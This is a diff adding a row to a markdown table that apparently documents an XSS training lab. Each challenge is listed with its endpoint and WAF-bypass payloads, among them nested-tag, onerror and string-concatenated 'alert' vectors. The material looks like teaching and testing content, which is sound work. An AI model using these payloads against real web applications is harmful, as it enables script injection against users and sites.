@@ -41,6 +41,7 @@ curl**.
 | blind | blind | Bug reports → staff console | `/reports` → `/admin/reports` | stored handler vector; fires in the moderator view | `srcdoc` + encoded call; fires in the moderator view |
 | noalert | reflected | Feedback (no-alert WAF) | `/feedback?msg=` | `<input type=image src=1 onerror=confirm(1)>` | `<object data=1 onerror=window['ale'+'rt'](1)>` |
 | decode | reflected | Coupon (double URL-decode) | `/coupon?code=` | double-encode a spaced handler | double-encode the `srcdoc` vector |
+| nested | reflected | Saved search (single-pass tag stripper) | `/saved?q=` | `<scr<script>ipt>alert(1)</script>` | `<scr<script>ipt>window['ale'+'rt']('xss')</scr</script>ipt>` |
 
 > **Three different WAF categories, not three strengths of the same blacklist:**
 > L1 = tags & JS URIs; L2 = function keywords + space/quote-prefixed handlers;
